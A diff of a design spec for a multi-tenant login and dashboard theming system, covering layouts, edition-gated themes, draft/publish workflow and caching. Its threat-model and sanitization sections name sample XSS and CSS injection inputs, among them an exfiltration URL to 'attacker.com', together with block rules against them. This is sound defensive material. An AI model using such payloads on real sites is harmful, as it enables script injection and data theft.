 ```
+Best for: Minimal, modern
 <!-- slide -->
 **Fullscreen**
-Background image fills screen, form overlaid.
-Best for: Visual brands, photography.
 ```
 ┌────────────────────────────┐
 │ ████ FULL BG IMAGE ████████│
-│ ████████████████████████████│
 │ ████ ┌──────────────┐ ████│
 │ ████ │  [LOGO]      │ ████│
 │ ████ │  Username    │ ████│
 │ ████ │  Password    │ ████│
 │ ████ │  [Login]     │ ████│
 │ ████ └──────────────┘ ████│
-│ ████████████████████████████│
 └────────────────────────────┘
 ```
+Best for: Visual brands
 <!-- slide -->
 **Overlay**
-Glass card floating over background.
-Best for: Creative, luxury brands.
 ```
 ┌────────────────────────────┐
 │ ▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓│
-│ ▓▓ ┌─────────────────┐ ▓▓▓│
-│ ▓▓ │ ╔═══glass════╗  │ ▓▓▓│
-│ ▓▓ │ ║  [LOGO]    ║  │ ▓▓▓│
-│ ▓▓ │ ║  Username  ║  │ ▓▓▓│
-│ ▓▓ │ ║  Password  ║  │ ▓▓▓│
-│ ▓▓ │ ║  [Login]   ║  │ ▓▓▓│
-│ ▓▓ │ ╚════════════╝  │ ▓▓▓│
-│ ▓▓ └─────────────────┘ ▓▓▓│
+│ ▓▓ ╔═══glass════════╗ ▓▓▓▓│
+│ ▓▓ ║  [LOGO]        ║ ▓▓▓▓│
+│ ▓▓ ║  Username      ║ ▓▓▓▓│
+│ ▓▓ ║  Password      ║ ▓▓▓▓│
+│ ▓▓ ║  [Login]       ║ ▓▓▓▓│
+│ ▓▓ ╚════════════════╝ ▓▓▓▓│
 └────────────────────────────┘
 ```
+Best for: Creative, luxury
 <!-- slide -->
 **Minimal**
-No branding panel. Clean, fast.
-Best for: Developer tools, B2B SaaS.
 ```
 ┌────────────────────────────┐
 │                            │
-│                            │
 │        [LOGO]              │
-│                            │
-│      Username: [_____]     │
-│      Password: [_____]     │
-│                            │
+│     Username: [_______]    │
+│     Password: [_______]    │
 │        [Login]             │
-│                            │
-│  ─── or continue with ───  │
+│  ── or continue with ──    │
 │   [Google] [Microsoft]     │
 │                            │
 └────────────────────────────┘
 ```
+Best for: Developer tools, B2B
 ````
-
-#### 5.6 Typography Panel
-| Control | Type | Example Fonts |
-|---|---|---|
-| Body font | Dropdown with preview | Inter, Roboto, Open Sans, Nunito, Poppins |
-| Headline font | Dropdown with preview | Cairo, Playfair Display, Outfit, Montserrat |
-
-#### 5.7 Components Panel
-| Control | Options | Preview |
-|---|---|---|
-| Button style | `rounded` / `square` / `pill` / `gradient` | Live button preview |
-| Card style | `glass` / `solid` / `minimal` / `bordered` / `floating` | Card preview |
-| Border radius | Slider 0-32px | Live preview of all components |
-
-#### 5.8 Custom Code Panel
-| Editor | Language | Validation |
-|---|---|---|
-| CSS editor | CSS (can use textarea initially, Monaco later) | Syntax validation |
-| HTML editor | HTML | Server-side sanitization, client-side preview |
 
 ---
 
-## 6. Login Page Layout Engine
+## 8. Dashboard Theme Engine
 
-### How [LoginView.tsx](file:///e:/Templates/NEXORA/NEXORA-Frontend/src/modules/auth/signin/src/presentation/views/LoginView.tsx) Renders Different Layouts
+### How It Works
+
+The existing [settings-provider.tsx](file:///e:/Templates/NEXORA/NEXORA-Frontend/src/core/providers/settings-provider.tsx) already controls 50+ layouts and 27 component styles. The change is WHERE the settings come from:
+
+| Before (❌) | After (✅) |
+|---|---|
+| All from localStorage | Merged from DB (4 layers) → cached in localStorage |
+| Per-browser, per-device | Per-user, cross-device |
+| Admin has zero control | Admin sets defaults + restrictions |
+| All layouts available to all | Edition-gated layout catalog |
+
+### What Users Can Pick (from `AllowedUserSettingsJson` whitelist)
+
+**Always allowed (accessibility):**
+- Dark / Light / System mode
+- Language
+- Compact mode
+
+**Allowed if tenant permits:**
+- Layout template (from `AllowedLayoutsJson`)
+- Color theme
+- Font size
+- Animation level
+- Sidebar position
+
+**Never allowed for regular users:**
+- Component styles (cards, buttons, inputs, etc.)
+- Custom CSS/HTML
+- Background themes
+- Gradient settings
+
+---
+
+## 9. Layout Catalog & Edition Gating
+
+### How Layouts Work
 
 ```mermaid
 flowchart TD
-    START["LoginView receives branding"]
-    START --> CHECK{"branding.loginLayout?"}
-    CHECK -->|"split"| SPLIT["Render: SplitLayout<br/>50/50 branding + form"]
-    CHECK -->|"centered"| CENTER["Render: CenteredLayout<br/>Logo above, form centered"]
-    CHECK -->|"fullscreen"| FULL["Render: FullscreenLayout<br/>BG image, form overlay"]
-    CHECK -->|"overlay"| OVERLAY["Render: OverlayLayout<br/>Glass card on background"]
-    CHECK -->|"minimal"| MIN["Render: MinimalLayout<br/>Clean, no branding panel"]
-    CHECK -->|"null/undefined"| SPLIT
+    DEV["NEXORA Dev Team<br/>Builds layouts in code"] --> CODE["50+ Layout Components<br/>(already exist in codebase)"]
+    CODE --> CATALOG["Layout Catalog<br/>(SystemSettings.LayoutCatalogJson)"]
 
-    SPLIT --> INJECT["Inject customCss as style tag"]
-    CENTER --> INJECT
-    FULL --> INJECT
-    OVERLAY --> INJECT
-    MIN --> INJECT
-    INJECT --> FONT["Load Google Font if fontFamily set"]
-    FONT --> RENDER["Render final page"]
+    SA["System Admin"] -->|"Marks free/paid"| CATALOG
+
+    CATALOG --> FREE["Free Tier<br/>5 layouts"]
+    CATALOG --> STARTER["Starter Tier<br/>12 layouts"]
+    CATALOG --> PRO["Professional Tier<br/>30 layouts"]
+    CATALOG --> ENT["Enterprise Tier<br/>ALL 50+ layouts"]
+
+    TENANT["Tenant (Professional Plan)"] -->|"Sees 30 layouts"| PICK["Picks + sets defaults"]
+    PICK -->|"Allows 10 for users"| USERS["Users pick from 10"]
 ```
 
-### CSS Injection Safety
+### Edition → Layout Mapping
 
-```mermaid
-flowchart LR
-    ADMIN["Tenant Admin<br/>writes CSS"] --> API["API receives CSS"]
-    API --> VALIDATE["Server validates:<br/>• Max 10KB<br/>• No @import<br/>• No url() to external<br/>• No javascript:"]
-    VALIDATE -->|"OK"| DB["Store in DB"]
-    VALIDATE -->|"Rejected"| ERROR["Return 400 error"]
-    DB --> FRONTEND["Frontend injects<br/>via scoped style tag"]
+| Edition | # Layouts | Example Layouts |
+|---|---|---|
+| **Free** | 5 | `navigation`, `modern`, `minimal`, `classic`, `compact` |
+| **Starter** | 12 | + `floating`, `elegant`, `tabbed`, `stacked`, `dual`, `dock`, `executive` |
+| **Professional** | 30 | + `glassmorphism`, `galaxy`, `neon`, `cinema`, `vault`, `hub`, `wizard`, `kanban`, `bento`, etc. |
+| **Enterprise** | ALL 50+ | + `terminal`, `chat`, `map`, `feed`, `crm`, `calendar`, all industry-specific |
+
+### Layout Catalog JSON Structure
+
+```json
+{
+  "layouts": [
+    { "slug": "navigation", "name": "Navigation", "edition": "Free", "category": "Standard" },
+    { "slug": "modern",     "name": "Modern",     "edition": "Free", "category": "Standard" },
+    { "slug": "glassmorphism", "name": "Glassmorphism", "edition": "Professional", "category": "Premium" },
+    { "slug": "kanban",     "name": "Kanban",     "edition": "Professional", "category": "Industry" },
+    { "slug": "terminal",   "name": "Terminal",   "edition": "Enterprise", "category": "Industry" }
+  ]
+}
 ```
+
+> [!NOTE]
+> Layouts are **NOT uploaded by tenants**. They are built by the NEXORA dev team and shipped in code updates. The system admin controls which edition unlocks which layout. This is simpler, safer, and more maintainable than user-uploaded themes.
 
 ---
 
-## 7. Component Style Catalog
-
-### How Each Style Affects the Login Page
-
-| Setting | `rounded` | `square` | `pill` | `gradient` |
-|---|---|---|---|---|
-| **LoginButtonStyle** | `border-radius: 8px` | `border-radius: 0` | `border-radius: 999px` | Gradient background + rounded |
-
-| Setting | `glass` | `solid` | `minimal` | `bordered` | `floating` |
-|---|---|---|---|---|---|
-| **LoginCardStyle** | `backdrop-blur-xl bg-white/10` | `bg-card` | No background, no border | `border-2` | `shadow-2xl` + offset |
-
----
-
-## 8. Theme Marketplace: Full Spec
+## 10. Theme Marketplace
 
 ### Theme Lifecycle
 
 ```mermaid
 stateDiagram-v2
-    [*] --> Draft: Admin creates theme
-    Draft --> Review: Submit for review
-    Review --> Published: Approved
-    Review --> Draft: Rejected (with feedback)
-    Published --> Archived: Discontinued
-    Archived --> Published: Reactivated
+    [*] --> Draft: System admin creates
+    Draft --> Active: Published
+    Active --> Archived: Deactivated
+    Archived --> Active: Reactivated
 
-    state Published {
+    state Active {
         [*] --> Free
-        [*] --> Premium
-        Free --> Premium: Upgraded
-        Premium --> Free: Made free
+        [*] --> EditionGated
     }
 ```
 
-### Theme Upload Flow
+### How Tenants Use Themes
 
 ```mermaid
 sequenceDiagram
-    participant SA as Super Admin
+    participant TA as Tenant Admin
+    participant Studio as Customizer Studio
     participant API as Backend API
     participant DB as Database
-    participant CDN as File Storage
 
-    SA->>SA: Design theme in Studio
-    SA->>SA: Click "Save as Theme Template"
-    SA->>API: POST /admin/login-themes<br/>{name, description, themeDataJson, previewImage, isFree, price, edition}
-    API->>CDN: Upload preview image
-    CDN-->>API: Image URL
-    API->>DB: INSERT LoginTheme
-    DB-->>API: Theme ID
-    API-->>SA: 201 Created
+    TA->>Studio: Opens Presets/Themes panel
+    Studio->>API: GET /login-themes?edition=Professional
+    API->>DB: SELECT WHERE IsActive AND edition <= tenant.edition
+    DB-->>API: Available themes
+    API-->>Studio: Theme gallery
 
-    Note over SA: Theme is now in marketplace!
+    TA->>Studio: Clicks "Preview" on a theme
+    Studio->>Studio: Load theme data into preview (no save)
 
-    participant TA as Tenant Admin
-    TA->>API: GET /login-themes?edition=Professional
-    API->>DB: SELECT WHERE IsActive AND (IsFree OR RequiredEdition <= tenant.edition)
-    DB-->>API: [theme1, theme2, ...]
-    API-->>TA: Theme gallery data
-    TA->>TA: Preview theme in Studio
-    TA->>API: PUT /tenants/my/settings<br/>{...theme.themeDataJson}
-    API->>DB: UPDATE TenantSettings
-    Note over TA: Theme applied!
+    TA->>Studio: Clicks "Apply Theme"
+    Studio->>Studio: Populate all settings from theme.themeDataJson
+    Note over Studio: Admin can still tweak individual settings
+
+    TA->>Studio: Clicks "Save Draft"
+    Studio->>API: PUT /tenants/my/settings/draft
+    API->>DB: Save to DraftBrandingJson
+
+    TA->>Studio: Clicks "Publish"
+    Studio->>API: POST /tenants/my/settings/publish
+    API->>DB: Copy draft → live settings
 ```
-
-### Theme Data Structure
-
-```json
-{
-  "id": "uuid",
-  "name": "Corporate Glass",
-  "slug": "corporate-glass",
-  "description": "Premium glassmorphism theme with elegant typography",
-  "category": "Professional",
-  "previewImageUrl": "/themes/corporate-glass/preview.png",
-  "thumbnailImageUrl": "/themes/corporate-glass/thumb.png",
-  "themeDataJson": {
-    "loginLayout": "overlay",
-    "loginCardStyle": "glass",
-    "loginCardRadius": 16,
-    "loginButtonStyle": "pill",
-    "backgroundType": "gradient",
-    "backgroundValue": "linear-gradient(135deg, #667eea 0%, #764ba2 100%)",
-    "backgroundOverlayOpacity": 0.3,
-    "fontFamily": "Inter",
-    "headlineFontFamily": "Playfair Display",
-    "loginAnimationStyle": "gradient-flow",
-    "showFeatureCards": false,
-    "showPoweredBy": true,
-    "socialButtonLayout": "horizontal"
-  },
-  "isFree": false,
-  "requiredEdition": "Professional",
-  "price": 0,
-  "currency": "USD",
-  "displayOrder": 10,
-  "isActive": true,
-  "isSystem": true,
-  "usageCount": 0
-}
-```
-
-### Pricing Model
-
-| Tier | Price | Layouts Available | Features |
-|---|---|---|---|
-| **Free** | $0 | `split`, `centered`, `minimal` | Basic colors, logo, headline |
-| **Starter** | Included in plan | + `fullscreen` | + Custom CSS, background image |
-| **Professional** | Included in plan | + `overlay` + all layouts | + Custom HTML, fonts, feature cards, themes library |
-| **Enterprise** | Included in plan | All + custom layouts | + CSS/HTML injection, analytics, A/B testing, no "Powered by" |
-
-> [!NOTE]
-> Themes are NOT separately priced — they are gated by the tenant's **subscription edition**. A tenant on the "Professional" plan gets access to all Professional themes. This aligns with the existing subscription/edition system.
 
 ---
 
-## 9. Security Analysis
+## 11. Draft / Publish Workflow
 
-### Threat Model
+### Flow
 
-| Threat | Vector | Mitigation |
-|---|---|---|
-| **XSS via Custom HTML** | `<script>alert('xss')</script>` | Server-side HTML sanitization (HtmlSanitizer NuGet). Strip all `<script>`, `<iframe>`, event handlers |
-| **CSS injection** | `background: url(javascript:...)` | Block `javascript:` in CSS. Block `@import`. Block `url()` to external domains |
-| **Data exfiltration via CSS** | `background: url(attacker.com?data=...)` | Block external URLs in custom CSS |
-| **Denial of service** | 100MB custom CSS uploaded | Max 10KB limit on `CustomCss` and `CustomHtml` |
-| **Theme supply chain** | Malicious system-created theme | All themes created by super admin only. No user-uploaded themes |
+```mermaid
+flowchart LR
+    EDIT["Admin edits in Studio"] --> DRAFT["Saved as Draft<br/>(DraftBrandingJson)"]
+    DRAFT --> PREVIEW["Preview in Studio<br/>(live iframe)"]
+    PREVIEW -->|"Happy"| PUBLISH["Publish<br/>(copy draft → live)"]
+    PREVIEW -->|"Not happy"| EDIT
+    DRAFT -->|"Abandon"| DISCARD["Discard Draft<br/>(delete DraftBrandingJson)"]
+```
+
+**Why this matters:**
+- Prevents half-done or broken login pages from going live
+- Admin can preview on all devices before publishing
+- Aligns with Shopify's proven workflow
+
+---
+
+## 12. Full Customization Scope
+
+### Everything That Can Be Customized
+
+| Category | Elements | System | Who Manages |
+|---|---|---|---|
+| **Auth: Login** | Layout, background, card, button, fonts, CSS, HTML, features, footer, SSO, animation, text overrides | A | Tenant admin |
+| **Auth: Register** | Same branding as login (shared settings) | A | Tenant admin |
+| **Auth: 2FA** | Logo, colors, text | A | Tenant admin |
+| **Auth: Password Reset** | Logo, colors, text | A | Tenant admin |
+| **Auth: Error Pages** | Logo, colors, custom message | A | Tenant admin (v1.1) |
+| **Dashboard: Layouts** | 50+ templates, edition-gated | B | System admin (catalog), Tenant admin (defaults), User (pick) |
+| **Dashboard: Components** | Buttons, cards, inputs, selects, switches, tables, badges, modals, tooltips, trees, forms, toasts, loading, date pickers, calendars, checkboxes, radios | B | Tenant admin |
+| **Dashboard: Colors** | 22 themes + custom hex, light/dark backgrounds, gradients | B | Tenant admin, User (if allowed) |
+| **Dashboard: Typography** | Google Fonts for body + headlines | B | Tenant admin |
+| **Dashboard: Animations** | Level, hover effects, speed | B | Tenant admin |
+| **Dashboard: Spacing** | Border radius, spacing size, compact mode | B | Tenant admin, User (compact) |
+| **Branding: Logo** | Logo image, type, animation, size | Both | Tenant admin |
+| **Branding: Favicon** | Favicon image | Both | Tenant admin |
+| **Email Templates** | Header logo, colors, footer, sender info | — | Tenant admin (v1.1) |
+| **Loading Screens** | Style (spinner/dots/bars/pulse/wave/orbit/ripple/...) | B | Tenant admin |
+| **Compliance** | Terms of Service URL, Privacy Policy URL | A | Tenant admin |
+| **White-label** | "Powered by NEXORA" toggle | A | Tenant admin (Enterprise) |
+
+---
+
+## 13. Security Analysis
+
+### Threats & Mitigations
+
+| Threat | Mitigation |
+|---|---|
+| XSS via Custom HTML | Server-side HtmlSanitizer: strip `<script>`, `<iframe>`, event handlers, `javascript:` URIs |
+| CSS injection | Block `javascript:`, `@import`, external `url()` in CustomCss |
+| Data exfiltration via CSS | Block external URLs |
+| DoS via large payloads | Max 10KB for CustomCss, CustomHtml. Max 20KB for JSON blobs |
+| Privilege escalation | Backend validates permissions on every PUT. Frontend hides UI but backend enforces |
+| Theme data manipulation | ThemeDataJson is read-only for tenants. Only system admins create themes |
 
 ### Sanitization Pipeline
 
 ```mermaid
 flowchart LR
-    INPUT["Raw HTML<br/>from tenant admin"] --> SANITIZE["HtmlSanitizer<br/>(server-side)"]
-    SANITIZE --> STRIP["Strip:<br/>• script tags<br/>• iframe tags<br/>• onclick/onload<br/>• javascript: URIs<br/>• data: URIs"]
-    STRIP --> ALLOW["Allow:<br/>• div, p, h1-h6, span<br/>• img (src validated)<br/>• a (href validated)<br/>• Classes and IDs"]
-    ALLOW --> STORE["Store sanitized<br/>HTML in DB"]
+    INPUT["Raw HTML"] --> SANITIZE["HtmlSanitizer<br/>(server-side)"]
+    SANITIZE --> ALLOWED["Allow: div, p, h1-h6, span, img, a, ul, ol, li"]
+    SANITIZE --> STRIPPED["Strip: script, iframe, onclick, onload, javascript:, data:"]
+    ALLOWED --> DB["Store sanitized in DB"]
 ```
 
 ---
 
-## 10. Performance Strategy
-
-### Caching Architecture
-
-```mermaid
-flowchart TD
-    REQUEST["User loads login page"]
-    REQUEST --> CACHE{"Tenant branding<br/>in memory cache?"}
-    CACHE -->|"Hit"| SERVE["Serve cached branding<br/>(< 1ms)"]
-    CACHE -->|"Miss"| DB["Query database"]
-    DB --> STORE_CACHE["Store in cache<br/>(TTL: 5 min)"]
-    STORE_CACHE --> SERVE
-
-    INVALIDATE["Admin saves settings"] --> CLEAR["Clear cache for tenant"]
-```
+## 14. Performance & Caching
 
 | Concern | Strategy |
 |---|---|
-| **Google Fonts loading** | Preload via `<link rel="preconnect">` + `<link rel="stylesheet">`. Use `font-display: swap` |
-| **Background images** | Serve via CDN. Lazy load with blur placeholder |
-| **Custom CSS size** | Max 10KB. Minified before injection |
-| **Theme gallery images** | Thumbnails: 400x300, WebP format, lazy loaded |
-| **Settings Provider merge** | Pure computation, no DOM. Runs once on mount |
-| **Live preview iframe** | Same-origin, `postMessage` for real-time sync. No full page reload |
+| Settings API call | ONE merged endpoint. Cached in localStorage (TTL: 5 min). Max 1 API call per session |
+| Google Fonts | `<link rel="preconnect">` + `font-display: swap` + generic fallback |
+| Background images | CDN-served, lazy load with blur placeholder |
+| Custom CSS | Max 10KB, scoped to `.custom-css-scope` |
+| Theme gallery images | Thumbnails: 400x300 WebP, lazy loaded |
+| Live preview | Same-origin `postMessage`, no full reload |
+| Studio bundle | Lazy-loaded (not in main bundle), code-split |
 
 ---
 
-## 11. Edge Cases & Error Handling
+## 15. Edge Cases
 
-| # | Edge Case | Handling |
+| # | Case | Handling |
 |---|---|---|
-| 1 | Tenant has no settings record | All fields `null` → use platform defaults everywhere |
-| 2 | `DashboardThemeJson` contains invalid JSON | Catch parse error → fall back to platform defaults, log warning |
-| 3 | `DashboardThemeJson` has unknown keys | Ignored by frontend (spread operator picks only known keys) |
-| 4 | User's localStorage has stale layout template | Validated against `AllowedLayoutsJson`. If not allowed, reset to default |
-| 5 | Custom CSS breaks login page layout | Login form has `!important` fallbacks on critical styles. CSS is scoped to `.custom-css-scope` |
-| 6 | Custom HTML is empty string vs null | Treat `""` as null (no injection) |
-| 7 | Google Font name doesn't exist | `font-display: swap` + generic fallback (`sans-serif`) |
-| 8 | Background image fails to load | CSS fallback to `background-color` |
-| 9 | Tenant admin deletes logo but favicon remains | Each field is independent. Favicon stays |
-| 10 | Super admin changes theme while tenant is using it | Themes are **snapshots** — applied data is copied to [TenantSettings](file:///e:/Templates/NEXORA/NEXORA-Frontend/src/modules/system/tenants/src/domain/entities/TenantSettings.ts#77-83), not referenced. Theme changes don't auto-propagate |
-| 11 | RTL language with custom CSS | Custom CSS gets RTL-aware container class (`.rtl .custom-css-scope`) |
-| 12 | Multiple browser tabs with different settings after admin change | New settings load on next page refresh. No WebSocket push needed |
-| 13 | `allowUserThemeOverride` changed from true → false | On next login, localStorage overrides are ignored. Settings panel shows "Managed by admin" badge |
-| 14 | Tenant downgrades plan → loses access to layout | Frontend checks `allowedLayouts`. Restricted layouts show lock icon + upgrade CTA |
+| 1 | No tenant settings record | All null → platform defaults |
+| 2 | Invalid DashboardThemeJson | Catch parse → fall back to platform defaults |
+| 3 | Unknown keys in JSON | Ignored (spread picks known keys only) |
+| 4 | User picks restricted layout | Validated against `AllowedLayoutsJson`, reset if not allowed |
+| 5 | Custom CSS breaks layout | Form has `!important` fallbacks, CSS scoped |
+| 6 | Google Font doesn't exist | `font-display: swap` + `sans-serif` fallback |
+| 7 | Background image fails | CSS fallback to `background-color` |
+| 8 | `allowUserThemeOverride` → false | User panel shows "Managed by admin" badge, localStorage ignored |
+| 9 | Tenant downgrades edition | Restricted layouts show lock icon + upgrade CTA |
+| 10 | RTL language + custom CSS | RTL-aware container class `.rtl .custom-css-scope` |
+| 11 | Draft exists but not published | Login page shows live settings, studio shows draft |
+| 12 | System admin changes theme template | Themes are snapshots — applied data copied, not referenced |
+| 13 | User clears browser cache | Next load fetches from DB, rebuilds localStorage cache |
 
 ---
 
-## 12. Migration Strategy
-
-### Backward Compatibility
+## 16. Migration Strategy
 
 ```mermaid
 flowchart TD
-    MIGRATE["Run EF Migration"]
-    MIGRATE --> ADD["Add 21 new columns<br/>(all nullable, with defaults)"]
-    ADD --> EXISTING["Existing tenants:<br/>All new fields = NULL"]
-    EXISTING --> BEHAVE["Behavior:<br/>NULL = use platform defaults<br/>= ZERO impact on existing tenants"]
-    ADD --> NEW["New tenants:<br/>Can use all new fields"]
+    MIGRATE["EF Migration"] --> ADD["Add 30 nullable columns<br/>+ 1 User column<br/>+ 2 new tables"]
+    ADD --> EXISTING["Existing tenants:<br/>All new fields = NULL<br/>= platform defaults"]
+    EXISTING --> ZERO["ZERO impact on<br/>existing behavior"]
+    ADD --> LS["Existing localStorage users:<br/>Still works as before<br/>Until backend sync kicks in"]
 ```
 
 > [!IMPORTANT]
-> **Zero breaking changes.** All new fields are nullable with sensible defaults. Existing tenants see NO difference until an admin explicitly configures them.
+> **Zero breaking changes.** All nullable with sensible defaults. Existing tenants see NO difference until explicitly configured.
 
 ---
 
-## 13. Pricing & Edition Gating
+## 17. Competitive Comparison
 
-### How It Works With Existing Subscription System
+| Feature | Auth0 | Okta | Shopify | Azure B2C | Clerk | WorkOS | **NEXORA** |
+|---|---|---|---|---|---|---|---|
+| Logo/Colors | ✅ | ✅ | ✅ | ✅ | ✅ | ✅ | ✅ |
+| Custom CSS | ✅ | ✅ | ✅ | ✅ | ✅ | ✅ | ✅ |
+| Custom HTML | ✅ | ❌ | ✅ | ✅ | ❌ | ✅ | ✅ |
+| Live preview studio | ❌ | ❌ | ✅ | ❌ | ❌ | ❌ | ✅ |
+| Login layout templates | ❌ | ❌ | ❌ | ❌ | ❌ | Split only | **5 layouts** |
+| Custom fonts | ❌ | ❌ | ✅ | ❌ | ❌ | ✅ | ✅ |
+| Theme marketplace | ❌ | ❌ | ✅ | ❌ | 6 prebuilt | ❌ | **✅** |
+| Dashboard theme control | ❌ | ❌ | ❌ | ❌ | ❌ | ❌ | **✅ (50+ layouts)** |
+| Component-level styling | ❌ | ❌ | ❌ | ❌ | CSS vars | ❌ | **✅ (27 components)** |
+| Per-user DB settings | ❌ | ❌ | N/A | ❌ | ❌ | ❌ | **✅** |
+| Edition-gated features | ❌ | ✅ | ✅ | ✅ | ✅ | ✅ | **✅** |
+| Draft/Publish | ❌ | ❌ | ✅ | ❌ | ❌ | ❌ | **✅** |
+| Text overrides per lang | ✅ | ❌ | ✅ | ❌ | ✅ | ✅ | **✅** |
+| Background image/video | ❌ | ❌ | ✅ | ✅ | ❌ | ❌ | **✅** |
+| ToS/Privacy links | ❌ | ❌ | ✅ | ❌ | ❌ | ✅ | **✅** |
 
-```mermaid
-flowchart TD
-    TENANT["Tenant"] --> EDITION{"Subscription<br/>Edition?"}
-    EDITION -->|"Free"| FREE["Free layouts only:<br/>split, centered, minimal<br/><br/>Features:<br/>• Logo, colors, name<br/>• No custom CSS/HTML<br/>• Powered by NEXORA"]
-    EDITION -->|"Starter"| STARTER["Starter layouts:<br/>+ fullscreen<br/><br/>Features:<br/>+ Background image<br/>+ Custom CSS<br/>+ Hide powered by"]
-    EDITION -->|"Professional"| PRO["All layouts<br/><br/>Features:<br/>+ Custom HTML<br/>+ Custom fonts<br/>+ Feature cards<br/>+ Theme library<br/>+ Animation styles"]
-    EDITION -->|"Enterprise"| ENT["All + Custom<br/><br/>Features:<br/>+ Dashboard theme control<br/>+ Lock user themes<br/>+ Analytics<br/>+ A/B testing"]
-```
-
-### How Gating is Implemented
-
-**Backend:** The `AllowedLayoutsJson` is populated based on the tenant's edition when their subscription is created/changed. The entitlements system already handles this.
-
-**Frontend:** The customizer studio checks `allowedLayouts` before rendering layout options. Locked options show a lock icon with "Upgrade to Professional" CTA.
-
----
-
-## 14. Impact Analysis
-
-### Impact on Existing System
-
-| Area | Impact | Risk |
-|---|---|---|
-| **Database** | 21 new columns on [TenantSettings](file:///e:/Templates/NEXORA/NEXORA-Frontend/src/modules/system/tenants/src/domain/entities/TenantSettings.ts#77-83) | 🟢 Low — all nullable, no schema break |
-| **API contracts** | New fields on existing DTOs | 🟢 Low — additive, old clients ignore new fields |
-| **Login page** | New rendering paths | 🟡 Medium — needs thorough testing per layout |
-| **Settings provider** | New merge logic | 🟡 Medium — must not break existing localStorage users |
-| **Bundle size** | New studio components | 🟢 Low — studio is lazy-loaded, not in main bundle |
-| **Performance** | Google Fonts, background images | 🟢 Low — preloading + CDN + cache |
-| **Security** | Custom CSS/HTML | 🟡 Medium — requires server-side sanitization |
-
-### Development Effort Summary
-
-| Phase | Files | Effort | Dependencies |
-|---|---|---|---|
-| Phase 1: ImageUploadField swap | 2 | 30 min | None |
-| Phase 2: Backend fields + migration | ~10 | 3 hours | None |
-| Phase 3: Frontend types + settings sync | ~8 | 2 hours | Phase 2 |
-| Phase 4: Login rendering engine | ~5 | 3 hours | Phase 2 |
-| Phase 5: Customizer Studio | ~15 new | 5 hours | Phase 3+4 |
-| Phase 6: Theme marketplace | ~8 new | 4 hours | Phase 2 |
-| Phase 7: Multi-page branding | ~6 | 3 hours | Phase 2 |
-| **Total** | **~54 files** | **~20 hours** | — |
-
-### Recommendation Matrix
-
-| Phase | Priority | Build Now? | Reason |
-|---|---|---|---|
-| Phase 1 | 🔴 Critical | **YES** | Quick win, fixes UX gap |
-| Phase 2 | 🔴 Critical | **YES** | Foundation for everything else |
-| Phase 3 | 🔴 Critical | **YES** | Core architecture fix (settings from backend) |
-| Phase 4 | 🟠 High | **YES** | Login page needs to render new fields |
-| Phase 5 | 🟠 High | **YES** | The star feature — visual customizer |
-| Phase 6 | 🟡 Medium | **After launch** | Revenue feature, can come in v1.1 |
-| Phase 7 | 🟡 Medium | **After launch** | Nice-to-have, not blocking |
+> [!CAUTION]
+> **NEXORA is the ONLY platform that offers dashboard layout control + component-level styling + login customizer studio + edition-gated layout catalog.** No competitor has this combination.
